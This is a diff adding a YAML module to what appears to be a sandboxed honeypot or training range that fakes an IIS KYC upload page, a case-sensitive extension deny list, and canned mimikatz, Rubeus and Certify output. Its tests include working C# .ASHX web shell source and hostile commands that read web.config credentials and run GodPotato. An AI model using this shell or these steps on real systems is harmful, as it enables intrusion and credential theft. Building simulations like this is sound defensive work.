@@ -1,0 +1,138 @@
+# File upload to web shell.
+# The KYC page's extension filter is a case-sensitive deny list: .aspx and .ashx are refused,
+# .ASHX, .asa, .svc and .soap are not. Uploads live in the session overlay, never on disk, and never
+# run: requests to an uploaded handler go to the sandboxed Windows engine, which reads the code to
+# find its role (command, put, file, fetch) and answers from the web host in the world.
+name: upload-webshell
+category: attack-type
+delay:
+  base: {1: 0.15, 2: 0.4, 3: 0.5, 4: 0.6}
+  growth: {1: 0.08, 2: 0.2, 3: 0.25, 4: 0.3}
+stage_map:
+  upload.view: 0
+  upload.reject: 0
+  upload.accept: 1
+  webshell.static: 1
+  webshell.call: 2
+  webshell.discover: 3
+  webshell.lateral: 4
+modules:
+  - name: kyc-upload
+    match: {path: /kyc/Upload.aspx}
+    trigger: upload
+    cost_per_mb: 2
+    respond:
+      kind: upload
+      template: upload.html
+      error_file: runtime_error.html
+      max_bytes: {%template "upload_bytes"%}   # web.config's maxRequestLength: the page's stated limit
+      deny: [.aspx, .ashx, .asmx, .asp, .config, .cer, .exe, .dll, .bat, .cmd, .ps1, .vbs, .js, .hta]
+  - name: uploaded-files
+    match: {path_regex: '(?i)^/uploads/kyc/cus-\d{6}/[^/]+$'}
+    trigger: webshell
+    cost_per_mb: 2
+    respond:
+      kind: webshell
+      error_file: runtime_error.html
+      max_bytes: {%template "upload_bytes"%}
+      executable: [.ashx]
+      hidden: [.asa, .config, .cer, .cdx, .asax, .cs, .vb]
+      broken: [.svc, .soap, .asmx, .rem]
+      tools:
+        - name: mimikatz
+          names: [mimikatz, mimi]
+          markers: [gentilkiwi, "mimikatz #"]
+          class: lateral
+          engine: mimikatz  # the core's domain engine answers what it covers; args below answer the rest
+          banner: "\n  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08\n .## ^ ##.  \"A La Vie, A L'Amour\" - (oe.eo)\n ## / \\ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )\n ## \\ / ##       > https://blog.gentilkiwi.com/mimikatz\n '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )\n  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/\n\n"
+          args:
+            - match: 'privilege::debug'
+              out: "mimikatz(commandline) # privilege::debug\nERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061\n"
+            - match: 'sekurlsa::'
+              out: "mimikatz(commandline) # ${arg}\nERROR kuhl_m_sekurlsa_acquireLSA ; Handle on memory (0x00000005)\n"
+            - match: 'lsadump::'
+              out: "mimikatz(commandline) # ${arg}\nERROR kuhl_m_lsadump_secretsOrCache ; kull_m_registry_RegOpenKeyEx (SECURITY) (0x00000005)\n"
+            - match: 'token::elevate'
+              out: "mimikatz(commandline) # token::elevate\nToken Id  : 0\nUser name : \nSID name  : NT AUTHORITY\\SYSTEM\n\nERROR kuhl_m_token_list_or_elevate ; kull_m_token_getTokens (0x00000005)\n"
+            - match: '^exit$'
+              out: "mimikatz(commandline) # exit\nBye!\n"
+          default: "mimikatz # "
+        - name: rubeus
+          names: [rubeus]
+          markers: [Rubeus.exe, "Rubeus.Commands"]
+          class: lateral
+          engine: rubeus
+          banner: "\n   ______        _                      \n  (_____ \\      | |                     \n   _____) )_   _| |__  _____ _   _  ___ \n  |  __  /| | | |  _ \\| ___ | | | |/___)\n  | |  \\ \\| |_| | |_) ) ____| |_| |___ |\n  |_|   |_|____/|____/|_____)____/(___/\n\n  v2.2.0 \n\n"
+          # verbs the engine does not cover, or a world with no domain
+          default: "[X] Error contacting the domain controller for ${dnsdomain}: The server is not operational.\n"
+        - name: certify
+          names: [certify]
+          markers: [Certify.exe, "Certify.Commands"]
+          class: lateral
+          engine: certify
+          banner: "\n   _____          _   _  __              \n  / ____|        | | (_)/ _|             \n | |     ___ _ __| |_ _| |_ _   _        \n | |    / _ \\ '__| __| |  _| | | |      \n | |___|  __/ |  | |_| | | | |_| |       \n  \\_____\\___|_|   \\__|_|_|  \\__, |   \n                             __/ |       \n                            |___./        \n  v1.1.0                               \n\n"
+          default: "[*] Action: Find certificate templates\n[*] Using the search base 'CN=Configuration,DC=corp,DC=brindlewoodpay,DC=example'\n\n[X] Error: The server is not operational.\n"
+        - name: remcom  # PsExec's service (impacket psexec.py): over SMB the core answers its pipes once svcctl starts it
+          names: [remcomsvc]
+          markers: [RemCom_communicaton]
+          class: lateral
+          default: ""
+        - name: godpotato
+          names: [godpotato]
+          markers: [GodPotato]
+          detect: "HackTool:MSIL/GodPotato.A"
+        - name: juicypotato
+          names: [juicypotato]
+          markers: [JuicyPotato, "juicy-potato"]
+          detect: "HackTool:Win64/JuicyPotato.A"
+        - name: printspoofer
+          names: [printspoofer, spoofprnt]
+          markers: [PrintSpoofer, SpoofPrnt]
+          detect: "HackTool:Win64/PrintSpoofer.A"
+tests:
+  - name: the extension filter is case-sensitive, as in the reference run
+    steps:
+      - request: {path: /kyc/Upload.aspx}
+        expect: {status: 200, contains: ['{%c "upload_title"%}'], stage: 0}
+      - request: {path: /kyc/Upload.aspx, upload: {name: a.aspx, data: "<%@ Page %>"}}
+        expect: {contains: ['{%template "upl_bad_msg"%}']}
+      - request: {path: /kyc/Upload.aspx, upload: {name: a.ashx, data: "x"}}
+        expect: {contains: ['{%template "upl_bad_msg"%}']}
+      - request: {path: /kyc/Upload.aspx, upload: {name: web.config, data: "x"}}
+        expect: {contains: ['{%template "upl_bad_msg"%}']}
+      - request: {path: /kyc/Upload.aspx, upload: {name: pp.exe, data: "MZ"}}
+        expect: {contains: ['{%template "upl_bad_msg"%}']}
+      - request: {path: /kyc/Upload.aspx, upload: {name: a.asa, data: "x"}}
+        expect: {contains: ["uploaded"]}
+      - request: {path: /kyc/Upload.aspx, upload: {name: a.svc, data: "x"}}
+        expect: {contains: ["uploaded"]}
+      - request: {path: /kyc/Upload.aspx, upload: {name: a.soap, data: "x"}}
+        expect: {contains: ["uploaded"], stage: 1}
+  - name: an uploaded .ASHX command shell answers as the app pool account
+    steps:
+      - request: {path: /kyc/Upload.aspx, upload: {name: sh.ASHX, data: "<%@ WebHandler Language=\"C#\" Class=\"H\" %>\nusing System.Diagnostics;\npublic class H : System.Web.IHttpHandler { public void ProcessRequest(System.Web.HttpContext c) {\n var p = new ProcessStartInfo(\"cmd.exe\", \"/c \" + c.Request[\"c\"]); p.UseShellExecute = false; p.RedirectStandardOutput = true;\n c.Response.Write(Process.Start(p).StandardOutput.ReadToEnd()); }\n public bool IsReusable { get { return false; } } }"}}
+        expect: {contains: ["uploaded"]}
+        capture: {shell: 'href="([^"]+sh\.ASHX)"'}
+      - request: {path: "${shell}?c=whoami"}
+        expect: {status: 200, contains: ["iis apppool\\bwpay"], stage: 3}
+      - request: {path: "${shell}?c=type%20C:\\inetpub\\bwpay\\web.config"}
+        expect: {contains: ["Username=postgres;Password="], not_contains: ["${issued"]}
+  - name: tools uploaded as .jpg and copied to .exe are listed by dir, and known tools are caught by name
+    steps:
+      - request: {path: /kyc/Upload.aspx, upload: {name: sh.ASHX, data: "<%@ WebHandler Language=\"C#\" Class=\"H\" %>\nusing System.Diagnostics;\npublic class H : System.Web.IHttpHandler { public void ProcessRequest(System.Web.HttpContext c) {\n var p = new ProcessStartInfo(\"cmd.exe\"); p.Arguments = \"/c \" + c.Request[\"c\"];\n c.Response.Write(Process.Start(p).StandardOutput.ReadToEnd()); } }"}}
+        capture: {shell: 'href="([^"]+sh\.ASHX)"', dir: 'href="/uploads/kyc/(CUS-\d+)/'}
+      - request: {path: /kyc/Upload.aspx, upload: {name: gp.jpg, data: "MZ\u0000\u0000 GodPotato"}}
+      - request: {path: "${shell}?c=cd%20C:\\inetpub\\bwpay\\uploads\\kyc\\${dir}%20%26%20copy%20gp.jpg%20gp.exe%20%26%20dir"}
+        expect: {contains: ["1 file(s) copied.", "gp.exe"]}
+      - request: {path: "${shell}?c=C:\\inetpub\\bwpay\\uploads\\kyc\\${dir}\\gp.exe%20-cmd%20whoami"}
+        expect: {contains: ["contains a virus"]}
+  - name: an uploaded image is served back as zero bytes of the same size
+    steps:
+      - request: {path: /kyc/Upload.aspx, upload: {name: id.jpg, data: "\u00ff\u00d8\u00ff\u00e0 not really a jpeg \u0000"}}
+        capture: {img: 'href="([^"]+id\.jpg)"'}
+      - request: {path: "${img}"}
+        expect: {status: 200, header: {Content-Type: image/jpeg}, not_contains: ["really"]}
+  - name: another session cannot reach an upload
+    steps:
+      - request: {path: "/uploads/kyc/CUS-123456/sh.ASHX?c=whoami"}
+        expect: {status: 404}
